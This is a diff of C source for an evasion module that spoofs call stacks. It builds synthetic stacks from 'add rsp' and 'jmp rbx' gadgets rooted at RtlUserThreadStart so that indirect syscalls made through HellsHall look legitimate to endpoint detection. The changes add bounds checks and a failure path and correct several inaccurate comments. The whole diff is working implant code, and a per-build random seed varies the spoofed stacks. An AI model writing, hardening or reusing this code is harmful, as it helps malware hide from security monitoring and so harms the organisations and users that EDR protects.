@@ -4,7 +4,7 @@
 #include "../Engine/NtApi.h"
 #include <intrin.h>
 
-/* Declared in HellsHall.asm— used in Init */
+/* Declared in HellsHall.asm; used only by the asm pivot, not by Init. */
 extern ULONG64 g_SpoofSavedRsp;
 extern ULONG64 g_SpoofSyntheticStack[32];
 extern DWORD   g_SpoofEnabled;
@@ -27,7 +27,7 @@ static ULONG  g_JmpRbxCount                  = 0;
 static PVOID  g_RtlThreadStart = NULL;
 
 /* Parses UNWIND_INFO and computes RSP deltas for the prologue.
- * Returns TRUE on clean parse. Output:
+ * Returns TRUE unconditionally; it does not validate malformed unwind data. Output:
  *   pAllocDelta = sum of UWOP_ALLOC_SMALL/LARGE (matches `add rsp, imm` epilogue)
  *   pTotalDelta = alloc + 8*pushes (full stack frame size)
  * Advancing `i` correctly for every opcode prevents desync when the array
@@ -186,14 +186,20 @@ DWORD g_SpoofInitFailStep = 0;
  *   [d1/8 + 1]       = jmp rbx                   (frame 2 gadget)
  *   [d1/8+d2/8 + 2]  = RtlUserThreadStart        (EDR-visible root)
  *   [5..10]          = forwarded syscall args     (filled at pivot time)
- * Caller must ensure d1/8+d2/8+2 is outside [5..10] so arg forwarding
- * does not overwrite RtlUserThreadStart. */
-static void BuildSyntheticStack(SPOOF_STACK_CONFIG* pCfg, PVOID addRspAddr, DWORD d1,
-                                 PVOID jmpRbxAddr, DWORD d2, PVOID rtlStart) {
+ * Caller must ensure both computed indices are < 32 and the root is outside
+ * [5..10] so arg forwarding does not overwrite RtlUserThreadStart. */
+static BOOL BuildSyntheticStack(SPOOF_STACK_CONFIG* pCfg, PVOID addRspAddr, DWORD d1,
+                                PVOID jmpRbxAddr, DWORD d2, PVOID rtlStart) {
+    DWORD frame2 = (d1 / 8) + 1;
+    DWORD root   = (d1 / 8) + (d2 / 8) + 2;
+    DWORD words  = (DWORD)(sizeof(pCfg->stack) / sizeof(pCfg->stack[0]));
+    if (frame2 >= words || root >= words) return FALSE;
+
     custom_memset(pCfg, 0, sizeof(SPOOF_STACK_CONFIG));
     pCfg->stack[0] = (ULONG64)addRspAddr;
-    pCfg->stack[(d1 / 8) + 1] = (ULONG64)jmpRbxAddr;
-    pCfg->stack[(d1 / 8) + (d2 / 8) + 2] = (ULONG64)rtlStart;
+    pCfg->stack[frame2] = (ULONG64)jmpRbxAddr;
+    pCfg->stack[root] = (ULONG64)rtlStart;
+    return TRUE;
 }
 
 BOOL StackSpoof_Init(void) {
@@ -227,29 +233,33 @@ BOOL StackSpoof_Init(void) {
 
         for (ULONG j = 0; j < g_JmpRbxCount; j++) {
             DWORD rootSlot = (d1 / 8) + (g_JmpRbxDelta[j] / 8) + 2;
-            if (rootSlot < 5 || rootSlot > 10) {
+            if (rootSlot < 32 && (rootSlot < 5 || rootSlot > 10)) {
                 jmpRbx = g_JmpRbxPool[j];
                 d2     = g_JmpRbxDelta[j];
                 break;
             }
         }
 
-        BuildSyntheticStack(&g_SpoofConfigPool[g_SpoofPoolCount],
-                            g_AddRspPool[i], d1, jmpRbx, d2, g_RtlThreadStart);
+        if (!BuildSyntheticStack(&g_SpoofConfigPool[g_SpoofPoolCount],
+                                 g_AddRspPool[i], d1, jmpRbx, d2, g_RtlThreadStart))
+            continue;
         g_SpoofPoolCount++;
     }
 
     if (g_SpoofPoolCount == 0) {
-        BuildSyntheticStack(&g_SpoofConfigPool[0],
-                            g_AddRspPool[0], g_AddRspDelta[0],
-                            g_JmpRbxPool[0], g_JmpRbxDelta[0],
-                            g_RtlThreadStart);
+        if (!BuildSyntheticStack(&g_SpoofConfigPool[0],
+                                 g_AddRspPool[0], g_AddRspDelta[0],
+                                 g_JmpRbxPool[0], g_JmpRbxDelta[0],
+                                 g_RtlThreadStart)) {
+            g_SpoofInitFailStep = 5;
+            return FALSE;
+        }
         g_SpoofPoolCount = 1;
     }
 
-    /* Populate the active synthetic stack with config 0.  This ensures
-     * the FallbackStatic path in HellsHall.asm always has valid gadgets,
-     * even if the per-call randomization copy fails. */
+    /* Populate the active synthetic stack with config 0 so SpoofPath has a
+     * valid stack if StackSpoof_CopyRandomConfig returns early. There is no
+     * FallbackStatic label in HellsHall.asm. */
     custom_memcpy(g_SpoofSyntheticStack, g_SpoofConfigPool[0].stack,
                   sizeof(g_SpoofConfigPool[0].stack));
 
@@ -267,8 +277,8 @@ void StackSpoof_Cleanup(void) {
 void StackSpoof_CopyRandomConfig(void) {
     if (g_SpoofPoolCount == 0) return;
 #if (POLY_SEED & 16)
-    /* 32-bit multiply-shift: index is strictly < poolCount. (A 64-bit
-     * product shifted by 32 is not bounded by poolCount.) */
+    /* Multiply-shift: the upper 32 bits of the 64-bit product give an index
+     * strictly < poolCount. A 32-bit product shifted by 32 would always be 0. */
     ULONG r32 = (ULONG)__rdtsc();
     ULONG index = (ULONG)(((ULONG64)r32 * (ULONG64)g_SpoofPoolCount) >> 32);
 #else
